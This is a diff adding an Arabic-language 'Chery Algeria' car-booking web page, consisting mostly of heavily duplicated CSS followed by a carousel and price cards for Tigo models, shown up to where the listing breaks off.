@@ -1,0 +1,1539 @@
+<!DOCTYPE html>
+
+<html lang="ar">
+<head>
+<link href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.10.5/font/bootstrap-icons.css" rel="stylesheet"/>
+<style>
+#loader {
+  position: fixed;
+  inset: 0;
+  background: white;
+  z-index: 9999;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  flex-direction: column;
+  transition: opacity 0.5s ease;
+}
+
+.loader-logo {
+  width: 120px;
+  margin-bottom: 20px;
+}
+
+.spinner {
+  width: 40px;
+  height: 40px;
+  border: 4px solid #e41e26;
+  border-top-color: transparent;
+  border-radius: 50%;
+  animation: spin 1s linear infinite;
+}
+
+@keyframes spin {
+  to {
+    transform: rotate(360deg);
+  }
+}
+</style>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>شيري الجزائر | Chery Algeria</title>
+<link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.rtl.min.css" rel="stylesheet"/>
+<style>
+header {
+  background-color: #e41e26;
+  color: #fff;
+  padding: 15px;
+}
+.header-container {
+  flex-direction: row;
+  text-align: right;
+}
+.logo {
+  width: 120px;
+  height: auto;
+}
+.header-text {
+  text-align: right;
+}
+.header-text h1 {
+  font-family: 'Tajawal', sans-serif;
+  font-size: 2.5rem;
+  color: #fff;
+  text-shadow: 2px 2px 5px rgba(0,0,0,0.4);
+  letter-spacing: 1px;
+}
+.header-text h3 {
+  font-size: 1rem;
+  margin: 0;
+}
+.carousel-inner img {
+  max-height: 250px;
+  object-fit: contain;
+}
+.carousel-control-prev,
+.carousel-control-next {
+  width: 50px;
+}
+.carousel-control-prev-icon,
+.carousel-control-next-icon {
+  background-color: rgba(0, 0, 0, 0.6);
+  border-radius: 50%;
+  width: 40px;
+  height: 40px;
+}
+.card {
+  border-radius: 30px;
+  overflow: hidden;
+  transition: transform 0.3s, box-shadow 0.3s;
+}
+.card:hover {
+  transform: translateY(-5px);
+  box-shadow: 0 0 15px rgba(228, 30, 38, 0.4);
+}
+.card img {
+  border-radius: 12px;
+  height: 160px;
+  object-fit: cover;
+}
+.navbar-collapse {
+  background-color: #fff; /* أبيض */
+  border-radius: 0 0 15px 15px;
+  box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+  padding: 10px;
+}
+
+.navbar-nav .nav-link {
+  color: #e41e26;
+  margin: 5px 0;
+  text-align: center;
+  font-weight: 600;
+}
+
+.navbar-nav .nav-link:hover {
+  background-color: #f8f9fa;
+  border-radius: 8px;
+}
+  /* تحسين شكل قائمة القائمة (navbar) */
+/* تحسين مظهر القائمة عند فتحها */
+.navbar-collapse {
+  background-color: #ffffff; /* أو أي لون آخر */
+  border-radius: 0 0 15px 15px;
+  box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+  padding: 10px;
+}
+
+/* اجعل روابط القائمة مرئية بوضوح */
+.navbar-nav .nav-link {
+  color: #e41e26 !important; /* لون أحمر واضح */
+  font-weight: bold;
+}
+
+/* عند تمرير الفأرة */
+.navbar-nav .nav-link:hover {
+  background-color: #f1f1f1;
+  border-radius: 5px;
+}
+  .nav-link[href="#prices"] {
+  color: red !important;
+}
+
+img {
+  max-width: 100%;
+  height: auto;
+  display: block;
+}
+
+.product-card {
+  overflow: visible !important;
+}
+.card {
+  min-height: 350px; /* زيد الرقم حسب ما تحب */
+}
+.card {
+  display: flex;
+  flex-direction: column;
+  justify-content: space-between;
+  height: 100%; /* مهم باش ياخذ كامل الطول */
+}
+
+.card .btn-order {
+  margin-top: auto;
+}
+ <style>
+.card {
+  display: flex;
+  flex-direction: column;
+  justify-content: space-between;
+  height: 100%;
+}
+.card .btn-order {
+  margin-top: auto;
+}
+.card {
+  display: flex;
+  flex-direction: column;
+  justify-content: start; /* بدل space-between */
+  min-height: 380px;
+  padding: 15px; /* شوية padding */
+}
+
+.card img {
+  margin-bottom: 10px; /* يخلي مسافة صغيرة تحت الصورة */
+}
+
+.card-body {
+  flex-grow: 1;
+  display: flex;
+  flex-direction: column;
+  justify-content: space-between;
+}
+
+.btn-order {
+  margin-top: 15px;
+  align-self: start; /* أو center حسب ذوقك */
+}
+
+.card {
+  display: flex;
+  flex-direction: column;
+  justify-content: start;
+  min-height: 400px;
+  padding: 10px;
+}
+
+.card img {
+  margin-top: 30px;       /* نزول الصورة */
+  margin-bottom: 5px;    /* مسافة بين الصورة والعنوان */
+  height: 130px;
+  object-fit: cover;
+}
+
+.card-body {
+  flex-grow: 1;
+  display: flex;
+  flex-direction: column;
+  justify-content: start;
+}
+
+.card-title {
+  margin-bottom: 8px; /* مسافة تحت اسم السيارة */
+  font-size: 1.2rem;
+}
+
+.card-text {
+  font-size: 0.95rem;
+  margin-bottom: 15px; /* مسافة قبل*
+.card {
+  display: flex;
+  flex-direction: column;
+  justify-content: space-between;
+  min-height: 420px; /* زدت الطول شوية */
+  border-radius: 20px;
+  overflow: hidden;
+  box-shadow: 0 0 10px rgba(0,0,0,0.1);
+}
+
+.card-img-top {
+  height: 180px;
+  object-fit: cover;
+  margin-bottom: 10px;
+}
+
+.card-body {
+  display: flex;
+  flex-direction: column;
+  flex-grow: 1;
+}
+
+.card-title, .card-text {
+  margin-bottom: 10px;
+}
+
+.btn-order {
+  margin-top: auto;
+  width: 100%;
+  align-self: stretch;
+}
+.card {
+  display: flex;
+  flex-direction: column;
+  height: 430px; /* طول الكادر */
+  border-radius: 20px;
+  overflow: hidden;
+  box-shadow: 0 4px 8px rgba(0,0,0,0.1);
+}
+
+.card img {
+  height: 180px; /* صورة أطول */
+  object-fit: cover;
+  border-radius: 0;
+  margin-top: 10px;
+}
+
+.card-body {
+  display: flex;
+  flex-direction: column;
+  justify-content: flex-start;
+  flex: 1;
+  padding: 15px;
+}
+
+.card-title {
+  font-size: 1.2rem;
+  margin-bottom: 0.5rem;
+}
+
+.card-text {
+  font-size: 0.9rem;
+  margin-bottom: auto; /* هذا هو المفتاح */
+}
+
+.btn-order {
+  margin-top: 15px;
+  width: 100%;
+}
+.card {
+  display: flex;
+  flex-direction: column;
+  justify-content: start;
+  min-height: 420px; /* زيد حسب الطول لي تحب */
+  padding: 15px;
+}
+
+.card img {
+  height: 180px;
+  object-fit: cover;
+  margin-bottom: 10px;
+}
+
+.card-title {
+  margin-bottom: 10px;
+}
+
+.card .btn-order {
+  margin-top: auto;
+}
+.card {
+  display: flex;
+  flex-direction: column;
+  justify-content: space-between;
+  min-height: 420px; /* زيد حسب الطول لي تحب */
+}
+
+.card-img-top {
+  height: 180px !important; /* كبر الصورة */
+  object-fit: cover;
+  margin-bottom: 10px;
+}
+
+.card-body {
+  flex-grow: 1;
+  display: flex;
+  flex-direction: column;
+  justify-content: flex-start;
+}
+
+.card-title {
+  margin-bottom: 5px;
+  font-size: 16px;
+}
+
+.card-text {
+  margin-bottom: 10px;
+  font-size: 14px;
+}
+
+.card .btn {
+  margin-top: auto; /* يخلي الزر دايمًا في الأسفل */
+}
+/* زر الطلب */
+.order-btn {
+  background-color: #e50914;
+  color: white;
+  padding: 10px 20px;
+  font-size: 18px;
+  border: none;
+  border-radius: 8px;
+  cursor: pointer;
+}
+.order-btn:hover {
+  background-color: #c40812;
+}
+
+/* المودال */
+.modal {
+  display: none;
+  position: fixed;
+  z-index: 9999;
+  left: 0; top: 0;
+  width: 100%; height: 100%;
+  background-color: rgba(0,0,0,0.6);
+}
+
+.modal-content {
+  background: white;
+  margin: 5% auto;
+  padding: 20px;
+  width: 90%;
+  max-width: 500px;
+  border-radius: 12px;
+  text-align: center;
+  animation: fadeIn 0.3s ease;
+}
+
+.close {
+  float: right;
+  font-size: 28px;
+  cursor: pointer;
+}
+
+.card-images {
+  display: flex;
+  justify-content: space-around;
+  margin: 15px 0;
+}
+.card-images img {
+  width: 180px;
+  border: 1px solid #ddd;
+  border-radius: 8px;
+}
+.card-images p {
+  font-size: 14px;
+}
+
+.card-form {
+  display: flex;
+  flex-direction: column;
+  gap: 10px;
+}
+.card-form input {
+  padding: 8px;
+  border-radius: 6px;
+  border: 1px solid #ccc;
+}
+.card-form button {
+  background: #e50914;
+  color: white;
+  padding: 10px;
+  border: none;
+  border-radius: 8px;
+  cursor: pointer;
+}
+.card-form button:hover {
+  background: #c40812;
+}
+
+@keyframes fadeIn {
+  from { opacity: 0; transform: translateY(-10px); }
+  to { opacity: 1; transform: translateY(0); }
+}
+
+</style>
+<link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@700&amp;display=swap" rel="stylesheet"/>
+<style>
+    :root{
+      --gold:#d4af37; /* ذهبي */
+      --gold-dark:#b68d27;
+      --bg:#f6f7fb;
+      --card:#ffffff;
+      --text:#1b1f23;
+      --muted:#6b7280;
+      --danger:#dc2626;
+      --success:#16a34a;
+      --radius:16px;
+      --shadow:0 10px 30px rgba(0,0,0,.08);
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0; background:var(--bg); color:var(--text);
+      font-family:"Cairo", system-ui, -apple-system, Segoe UI, Roboto, Arial;
+    }
+    .container{
+      max-width:1100px; margin:32px auto; padding:0 16px;
+    }
+    .header{ display:flex; align-items:center; justify-content:space-between; margin-bottom:20px }
+    .brand{ display:flex; align-items:center; gap:10px; font-weight:700; font-size:20px; }
+    .brand .logo{ width:36px; height:36px; border-radius:12px; background:linear-gradient(135deg,var(--gold),var(--gold-dark)); display:grid; place-items:center; color:#fff; box-shadow:var(--shadow) }
+
+    .grid{ display:grid; grid-template-columns: 520px 1fr; gap:24px; }
+    @media (max-width: 980px){ .grid{ grid-template-columns:1fr; } }
+
+    .panel{ background:var(--card); border-radius:var(--radius); box-shadow:var(--shadow); padding:22px; }
+    h2{ margin:0 0 6px; font-size:22px }
+    p.lead{ margin:0 0 18px; color:var(--muted); font-size:14px }
+
+    /* فورم الطلب */
+    .form-row{ display:grid; grid-template-columns:1fr 1fr; gap:12px; }
+    .form-row-3{ display:grid; grid-template-columns:2fr 1fr 1fr; gap:12px; }
+    .field{ margin-bottom:14px; }
+    .label{ font-weight:600; margin-bottom:6px; font-size:14px; display:flex; align-items:center; gap:8px }
+    .control{ position:relative }
+    .control i{ position:absolute; inset-inline-start:12px; top:50%; transform:translateY(-50%); pointer-events:none; }
+    input[type="text"], input[type="tel"], input[type="email"], input[type="number"]{
+      width:100%; padding:12px 14px; padding-inline-start:40px; border:1px solid #e5e7eb; border-radius:10px; outline:none; background:#fff; font-size:15px; transition:border-color .2s, box-shadow .2s;
+    }
+    input:focus{ border-color:var(--gold); box-shadow:0 0 0 4px rgba(212,175,55,.15); }
+    .hint{ font-size:12px; color:var(--muted); margin-top:6px }
+    .error{ font-size:12px; color:var(--danger); margin-top:6px; display:none }
+    .ok{ font-size:12px; color:var(--success); margin-top:6px; display:none }
+
+    .actions{ display:flex; align-items:center; gap:10px; margin-top:10px }
+    .btn{ width:100%; padding:14px 16px; background:var(--gold); color:#fff; border:none; border-radius:12px; cursor:pointer; font-weight:700; font-size:16px; box-shadow:var(--shadow); transition:transform .08s ease, background .2s }
+    .btn:hover{ background:var(--gold-dark) }
+    .btn:active{ transform:translateY(1px) }
+    .secure{ display:flex; align-items:center; gap:8px; color:var(--muted); font-size:12px }
+
+    /* معاينة بطاقة مصغرة */
+    .mini-card{ background:linear-gradient(135deg,var(--gold),var(--gold-dark)); color:#fff; border-radius:14px; padding:16px; box-shadow:var(--shadow); min-height:120px; position:relative; overflow:hidden }
+    .mini-chip{ width:36px; height:26px; background:rgba(255,255,255,.5); border-radius:6px; position:absolute; top:16px; inset-inline-start:16px }
+    .mini-number{ letter-spacing:2px; font-weight:700; font-size:18px; margin-top:52px }
+    .mini-footer{ display:flex; gap:20px; margin-top:10px; font-size:12px; opacity:.95 }
+
+    /* لوحة الإرشادات + الصورة */
+    .guide{ position:relative }
+    .guide .image-wrap{ position:relative; overflow:hidden; border-radius:14px; background:#fff; border:1px solid #eee }
+    .guide img{ width:100%; height:auto; display:block }
+    .guide-note{ margin-top:12px; background:#fff; border:1px dashed var(--gold); color:#6b5b17; padding:12px; border-radius:12px; font-size:13px }
+    .bullet{ display:flex; gap:8px; align-items:flex-start; margin:6px 0; color:#4b5563; font-size:13px }
+    .bullet i{ color:var(--gold) }
+
+    .footer-note{ margin-top:16px; color:var(--muted); font-size:12px }
+    .success-box{ display:none; background:#ecfdf5; color:#065f46; border:1px solid #a7f3d0; padding:12px; border-radius:12px; margin-top:12px }
+    .danger-box{ display:none; background:#fef2f2; color:#991b1b; border:1px solid #fecaca; padding:12px; border-radius:12px; margin-top:12px }
+  </style><style>
+/* تكبير المودال تاع الطلب */
+#cardModal .modal-dialog {
+  max-width: 95% !important;
+  margin: 20px auto;
+}
+#cardModal .modal-content {
+  height: 95vh;
+}
+#cardModal .container {
+  max-width: 1200px;
+  width: 100%;
+}
+</style><link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css" rel="stylesheet"/><style>
+:root{
+  --primary:#e41e26; /* CHERY Red */
+  --bg:#ffffff;
+  --card:#ffffff;
+  --text:#111111;
+  --muted:#555555;
+  --radius:12px;
+  --shadow:0 4px 12px rgba(0,0,0,.08);
+}
+body{font-family:"Tajawal", sans-serif; background:var(--bg); color:var(--text);}
+#mainNav{position:sticky; top:0; z-index:1040; background:#fff; border-bottom:1px solid #eee}
+#mainNav .nav-link{color:var(--primary); font-weight:600}
+#mainNav .nav-link:hover{color:#b50f18}
+#mainNav .navbar-brand{font-weight:800; color:var(--primary)}
+.btn-primary-cta{background:var(--primary); border:none; color:#fff; border-radius:8px; padding:8px 14px; font-weight:700}
+.btn-primary-cta:hover{background:#b50f18}
+.section{padding:48px 16px}
+.section .section-title{color:var(--primary); margin:0 0 12px; font-size:26px; font-weight:800; text-align:center}
+.section .section-sub{text-align:center; color:var(--muted); margin-bottom:18px}
+.card-x, .testimonial, .accordion-item{background:var(--card); border-radius:var(--radius); box-shadow:var(--shadow); padding:18px; color:var(--text)}
+.testimonials{display:grid; gap:16px; grid-template-columns:repeat(auto-fill,minmax(260px,1fr))}
+.testimonial .title{font-weight:700; margin-bottom:8px; color:var(--primary)}
+.testimonial .muted{color:var(--muted)}
+footer{background:#f9f9f9; text-align:center; padding:18px; color:var(--muted); font-size:14px}
+#waBtn{position:fixed; bottom:18px; inset-inline-start:18px; z-index:1050; background:#25D366; color:#fff;
+  padding:12px 14px; border-radius:999px; box-shadow:var(--shadow); text-decoration:none; font-weight:700; font-size:14px}
+#waBtn:hover{filter:brightness(1.1)}
+#appLoader{position:fixed; inset:0; background:#fff; display:grid; place-items:center; z-index:2000}
+.loader-dot{width:10px;height:10px;border-radius:999px;background:var(--primary);animation:bounce 1s infinite alternate}
+.loader-dot:nth-child(2){animation-delay:.15s}
+.loader-dot:nth-child(3){animation-delay:.3s}
+@keyframes bounce{to{transform:translateY(-10px)}}
+.reveal{opacity:0; transform:translateY(12px); transition:opacity .6s ease, transform .6s ease}
+.reveal.show{opacity:1; transform:none}
+</style><style>
+/* Custom hamburger menu */
+.navbar-toggler {
+  border: none !important;
+  outline: none !important;
+  box-shadow: none !important;
+}
+.navbar-toggler-icon {
+  background-image: none !important;
+  width: 28px;
+  height: 2px;
+  background-color: #e41e26;
+  position: relative;
+  transition: all 0.3s;
+}
+.navbar-toggler-icon::before,
+.navbar-toggler-icon::after {
+  content: '';
+  position: absolute;
+  width: 28px;
+  height: 2px;
+  background-color: #e41e26;
+  left: 0;
+  transition: all 0.3s;
+}
+.navbar-toggler-icon::before {
+  top: -8px;
+}
+.navbar-toggler-icon::after {
+  top: 8px;
+}
+</style><style>
+.navbar-nav .nav-link {
+  color: #111 !important;
+  font-weight: 600;
+  padding: 8px 12px;
+}
+.navbar-nav .nav-link:hover,
+.navbar-nav .nav-link.active {
+  color: #e41e26 !important;
+  background: transparent !important;
+}
+</style><style>
+/* Navbar clean layout */
+.navbar {
+  background: #fff;
+  border-bottom: 1px solid #eee;
+  padding: 0.5rem 1rem;
+}
+.navbar-brand {
+  font-weight: 800;
+  color: #e41e26 !important;
+}
+.navbar-nav {
+  gap: 12px;
+}
+.navbar-nav .nav-link {
+  color: #111 !important;
+  font-weight: 600;
+}
+.navbar-nav .nav-link:hover,
+.navbar-nav .nav-link.active {
+  color: #e41e26 !important;
+}
+</style><style>
+/* Navbar clean layout */
+.navbar {
+  background: #fff;
+  border-bottom: 1px solid #eee;
+  padding: 0.5rem 1rem;
+}
+.navbar-brand {
+  font-weight: 800;
+  color: #e41e26 !important;
+}
+.navbar-nav {
+  gap: 16px;
+}
+.navbar-nav .nav-link {
+  color: #111 !important;
+  font-weight: 600;
+}
+.navbar-nav .nav-link:hover,
+.navbar-nav .nav-link.active {
+  color: #e41e26 !important;
+}
+</style><style>
+.navbar-toggler {
+  border: none;
+}
+.navbar-toggler-icon {
+  background-image: url("data:image/svg+xml;charset=utf8,%3Csvg viewBox='0 0 30 30' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath stroke='rgb(228,30,38)' stroke-width='2' stroke-linecap='round' stroke-miterlimit='10' d='M4 7h22M4 15h22M4 23h22'/%3E%3C/svg%3E");
+}
+</style><style>
+.navbar {
+  background: #fff;
+  border-bottom: 1px solid #eee;
+  padding: 0.5rem 1rem;
+}
+.navbar-brand img {
+  height: 32px;
+}
+.navbar-nav .nav-link {
+  color: #111 !important;
+  font-weight: 600;
+  display: flex;
+  align-items: center;
+  gap: 6px;
+}
+.navbar-nav .nav-link:hover,
+.navbar-nav .nav-link.active {
+  color: #e41e26 !important;
+}
+.navbar-toggler {
+  border: none;
+}
+.navbar-toggler-icon {
+  background-image: url("data:image/svg+xml;charset=utf8,%3Csvg viewBox='0 0 30 30' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath stroke='rgb(228,30,38)' stroke-width='2' stroke-linecap='round' stroke-miterlimit='10' d='M4 7h22M4 15h22M4 23h22'/%3E%3C/svg%3E");
+}
+</style><style>
+.navbar {
+  background: #fff;
+  border-bottom: 1px solid #eee;
+  padding: 0.5rem 1rem;
+  flex-direction: column;
+  align-items: flex-start;
+}
+.navbar-brand img {
+  height: 40px;
+}
+.navbar-toggler {
+  border: none;
+}
+.navbar-toggler-icon {
+  background-image: url("data:image/svg+xml;charset=utf8,%3Csvg viewBox='0 0 30 30' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath stroke='rgb(228,30,38)' stroke-width='2' stroke-linecap='round' stroke-miterlimit='10' d='M4 7h22M4 15h22M4 23h22'/%3E%3C/svg%3E");
+}
+</style><style>
+.navbar {
+  background: #fff;
+  border-bottom: 1px solid #eee;
+  padding: 0.3rem 1rem;
+}
+.navbar-nav .nav-link {
+  color: #111 !important;
+  font-weight: 600;
+}
+.navbar-nav .nav-link:hover,
+.navbar-nav .nav-link.active {
+  color: #e41e26 !important;
+}
+.navbar-toggler {
+  border: none;
+}
+.navbar-toggler-icon {
+  background-image: url("data:image/svg+xml;charset=utf8,%3Csvg viewBox='0 0 30 30' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath stroke='rgb(228,30,38)' stroke-width='2' stroke-linecap='round' stroke-miterlimit='10' d='M4 7h22M4 15h22M4 23h22'/%3E%3C/svg%3E");
+}
+</style><style>
+.top-header {
+  background:#e41e26;
+  color:#fff;
+  padding:6px 12px;
+}
+.top-header .brand-text {
+  font-weight:800;
+  font-size:18px;
+  color:#fff;
+}
+.btn-reserve {
+  background:#fff;
+  color:#e41e26;
+  font-weight:700;
+  padding:6px 14px;
+  border-radius:6px;
+  text-decoration:none;
+}
+.btn-reserve:hover {
+  background:#f5f5f5;
+}
+.navbar {
+  background:#fff;
+  border-bottom:1px solid #eee;
+  padding:0.4rem 1rem;
+}
+.lang-btn {
+  background:#e41e26;
+  color:#fff !important;
+  font-weight:600;
+}
+.navbar-nav .nav-link {
+  color:#111 !important;
+  font-weight:600;
+}
+.navbar-nav .nav-link:hover,
+.navbar-nav .nav-link.active {
+  color:#e41e26 !important;
+}
+.navbar-toggler {
+  border:none;
+}
+.navbar-toggler-icon {
+  background-image:url("data:image/svg+xml;charset=utf8,%3Csvg viewBox='0 0 30 30' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath stroke='rgb(228,30,38)' stroke-width='2' stroke-linecap='round' stroke-miterlimit='10' d='M4 7h22M4 15h22M4 23h22'/%3E%3C/svg%3E");
+}
+</style><style>
+.top-header {
+  background:#e41e26;
+  color:#fff;
+  padding:6px 12px;
+}
+.top-header .brand-text {
+  font-weight:800;
+  font-size:18px;
+  color:#fff;
+}
+.btn-reserve {
+  background:#fff;
+  color:#e41e26;
+  font-weight:700;
+  padding:6px 14px;
+  border-radius:6px;
+  text-decoration:none;
+}
+.btn-reserve:hover {
+  background:#f5f5f5;
+}
+.navbar {
+  background:#fff;
+  border-bottom:1px solid #eee;
+  padding:0.4rem 1rem;
+}
+.lang-btn {
+  background:#e41e26;
+  color:#fff !important;
+  font-weight:600;
+}
+.navbar-nav .nav-link {
+  color:#111 !important;
+  font-weight:600;
+}
+.navbar-nav .nav-link:hover,
+.navbar-nav .nav-link.active {
+  color:#e41e26 !important;
+}
+.navbar-toggler {
+  border:none;
+}
+.navbar-toggler-icon {
+  background-image:url("data:image/svg+xml;charset=utf8,%3Csvg viewBox='0 0 30 30' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath stroke='rgb(228,30,38)' stroke-width='2' stroke-linecap='round' stroke-miterlimit='10' d='M4 7h22M4 15h22M4 23h22'/%3E%3C/svg%3E");
+}
+</style><style>
+.navbar {
+  background:#fff;
+  border-bottom:1px solid #eee;
+  padding:0.4rem 1rem;
+}
+.lang-btn {
+  background:#e41e26;
+  color:#fff !important;
+  font-weight:600;
+}
+.navbar-nav .nav-link {
+  color:#111 !important;
+  font-weight:600;
+}
+.navbar-nav .nav-link:hover,
+.navbar-nav .nav-link.active {
+  color:#e41e26 !important;
+}
+.navbar-toggler {
+  border:none;
+}
+.navbar-toggler-icon {
+  background-image:url("data:image/svg+xml;charset=utf8,%3Csvg viewBox='0 0 30 30' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath stroke='rgb(228,30,38)' stroke-width='2' stroke-linecap='round' stroke-miterlimit='10' d='M4 7h22M4 15h22M4 23h22'/%3E%3C/svg%3E");
+}
+</style><link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" rel="stylesheet"/><style>
+/* إخفاء زر "طلب الآن" اللي يجي بعد الفوتر مباشرة */
+footer + .btn.btn-danger,
+footer + a.btn.btn-danger {
+  display: none !important;
+}
+
+/* شريط الحقوق في الأسفل */
+footer {
+  position: fixed;
+  bottom: 0;
+  left: 0;
+  width: 100%;
+  background: #111;
+  color: #fff;
+  text-align: center;
+  padding: 10px 0;
+  z-index: 1000;
+}
+</style><style>
+#cardModal .modal-content {
+  width: 100% !important;
+  height: 100vh !important;
+  border-radius: 0 !important;
+  margin: 0 !important;
+  padding: 0 !important;
+}
+#cardModal .container {
+  max-width: 100% !important;
+  padding: 15px !important;
+}
+</style><style>
+#cardModal {
+  padding: 0 !important;
+}
+#cardModal .modal-dialog {
+  margin: 0 !important;
+  max-width: 100% !important;
+}
+#cardModal .modal-content {
+  width: 100% !important;
+  height: 100vh !important;
+  border-radius: 0 !important;
+  margin: 0 !important;
+  padding: 0 !important;
+}
+#cardModal .modal-body {
+  width: 100% !important;
+  height: 100% !important;
+  padding: 20px !important;
+  overflow-y: auto !important;
+}
+</style><style>
+.card img,
+.card-img-top {
+  width: 100% !important;
+  height: auto !important;
+  object-fit: contain !important;
+  max-height: 250px !important;
+}
+
+@media (max-width: 576px) {
+  .card img,
+  .card-img-top {
+    max-height: 200px !important;
+  }
+}
+</style><style>
+#customLoader {
+  position: fixed;
+  inset: 0;
+  background: white;
+  z-index: 9999;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+}
+#customLoader .loader-logo {
+  width: 120px;
+  height: auto;
+  animation: spinY 2s linear infinite;
+}
+@keyframes spinY {
+  from { transform: rotateY(0deg); }
+  to { transform: rotateY(360deg); }
+}
+</style><style>
+#customLoader {
+  position: fixed;
+  inset: 0;
+  background: white;
+  z-index: 9999;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  transition: opacity 1s ease; /* fade out effect */
+}
+#customLoader .loader-logo {
+  width: 120px;
+  height: auto;
+  animation: spinY 2s linear infinite;
+}
+@keyframes spinY {
+  from { transform: rotateY(0deg); }
+  to { transform: rotateY(360deg); }
+}
+</style><style>
+.card {
+  background: #fff;
+  border-radius: 16px;
+  box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+  overflow: hidden;
+  text-align: center;
+  transition: transform 0.3s, box-shadow 0.3s;
+}
+.card:hover {
+  transform: translateY(-8px);
+  box-shadow: 0 8px 20px rgba(0,0,0,0.2);
+}
+.card img {
+  transition: transform 0.4s ease;
+}
+.card:hover img {
+  transform: scale(1.05);
+}
+.card button {
+  background: linear-gradient(45deg, #e41e26, #ff4d4d);
+  color: #fff;
+  border: none;
+  padding: 12px;
+  margin: 10px;
+  border-radius: 30px;
+  font-size: 16px;
+  cursor: pointer;
+  transition: transform 0.2s;
+}
+.card button:hover {
+  transform: scale(1.1);
+}
+</style></head>
+<body>
+<div id="customLoader">
+<img alt="CHERY Logo" class="loader-logo" src="logo2.png"/>
+</div>
+<header>
+<div class="d-flex justify-content-center align-items-center gap-3 flex-wrap header-container"><img alt="CHERY Logo" class="logo" src="logo.png"/>
+<div class="header-text">
+<h1 class="m-0">CHERY ALGERIE</h1>
+<h3>احجز الآن</h3>
+</div>
+</div>
+<!-- أضف هذا بعد الـ <header> مباشرة -->
+</header><nav class="navbar">
+<div class="container d-flex justify-content-between align-items-center"><div style="display:flex; justify-content:space-between; align-items:center; width:100%;"><button aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation" class="navbar-toggler" data-bs-target="#navbarNav" data-bs-toggle="collapse" type="button"><span class="navbar-toggler-icon"></span></button><img alt="Mini Logo" height="28" src="logo.png"/><a class="btn btn-sm lang-btn" href="#">FR</a></div></div>
+<div class="collapse navbar-collapse" id="navbarNav">
+<ul class="navbar-nav ms-auto"><li class="nav-item"><a class="nav-link d-flex align-items-center gap-2" href="#home"><i class="fa fa-home" style="color:#e41e26;"></i><span>الرئيسية</span></a></li><li class="nav-item"><a class="nav-link d-flex align-items-center gap-2" href="#" onclick="showPrices(event)"><i class="fa fa-dollar-sign" style="color:#e41e26;"></i><span>الأسعار</span></a></li><li class="nav-item"><a class="nav-link d-flex align-items-center gap-2" href="#models"><i class="fa fa-car" style="color:#e41e26;"></i><span>الموديلات</span></a></li><li class="nav-item"><a class="nav-link d-flex align-items-center gap-2" href="#contact"><i class="fa fa-phone" style="color:#e41e26;"></i><span>تواصل معنا</span></a></li></ul>
+</div>
+</nav>
+<div class="container my-5">
+<h2 class="mb-4 text-center">
+<span>موديلاتنا</span>
+</h2>
+<div class="carousel slide position-relative mb-5" id="carouselHorizontal">
+<div class="carousel-inner">
+<div class="carousel-item active">
+<img alt="سيارة 1" class="d-block w-100" loading="lazy" src="car1.jpg"/>
+</div>
+<div class="carousel-item">
+<img alt="سيارة 2" class="d-block w-100" loading="lazy" src="car2.jpg"/>
+</div>
+<div class="carousel-item">
+<img alt="سيارة 3" class="d-block w-100" loading="lazy" src="car3.jpg"/>
+</div>
+<div class="carousel-item">
+<img alt="سيارة 4" class="d-block w-100" loading="lazy" src="car4.jpg"/>
+</div>
+<div class="carousel-item">
+<img alt="سيارة 5" class="d-block w-100" loading="lazy" src="car5.jpg"/>
+</div>
+<div class="carousel-item">
+<img alt="سيارة 6" class="d-block w-100" loading="lazy" src="car6.jpg"/>
+</div>
+</div>
+<button class="carousel-control-prev" data-bs-slide="prev" data-bs-target="#carouselHorizontal" type="button">
+<span aria-hidden="true" class="carousel-control-prev-icon"></span>
+<span class="visually-hidden">السابق</span>
+</button>
+<button class="carousel-control-next" data-bs-slide="next" data-bs-target="#carouselHorizontal" type="button">
+<span aria-hidden="true" class="carousel-control-next-icon"></span>
+<span class="visually-hidden">التالي</span>
+</button>
+</div>
+<h2 class="mb-4 text-center">
+<span>جميع الموديلات</span>
+</h2>
+<div class="row g-3">
+<div class="col-12 col-md-4">
+<div class="card">
+<img alt="سيارة 1" class="card-img-top" loading="lazy" src="car1.jpg" style="height: 100px; object-fit: cover;"/>
+<div class="card-body p-2">
+<h6 class="card-title">CHERRY TIGO 8 PRO</h6>
+<p class="card-text small">السعر: 5.399.000 DZD</p>
+<button class="btn btn-danger w-100" onclick="window.location.href='order.html'">طلب</button>
+</div>
+</div>
+</div>
+<div class="col-12 col-md-4">
+<div class="card">
+<img alt="سيارة 2" class="card-img-top" loading="lazy" src="car2.jpg" style="height: 100px; object-fit: cover;"/>
+<div class="card-body p-2">
+<h6 class="card-title">CHERRY TIGO 7 PRO</h6>
+<p class="card-text small">السعر: 4.599.000 DZD</p>
+<button class="btn btn-danger w-100" onclick="window.location.href='order.html'">طلب</button>
+</div>
+</div>
+</div>
+<div class="col-12 col-md-4">
+<div class="card">
+<img alt="سيارة 3" class="card-img-top" loading="lazy" src="car3.jpg" style="height: 100px; object-fit: cover;"/>
+<div class="card-body p-2">
+<h6 class="card-title">CHERRY TIGO 4 PRO</h6>
+<p class="card-text small">السعر:2.990.000 DZD</p>
+<button class="btn btn-danger w-100" onclick="window.location.href='order.html'">طلب</button>
+</div>
+</div>
+</div>
+<div class="col-12 col-md-4">
+<div class="card">
+<img alt="سيارة 4" class="card-img-top" loading="lazy" src="car4.jpg" style="height: 100px; object-fit: cover;"/>
+<div class="card-body p-2">
+<h6 class="card-title">CHERRY TIGO 2 PRO</h6>
+<p class="card-text small">السعر:1.990.000  DZD</p>
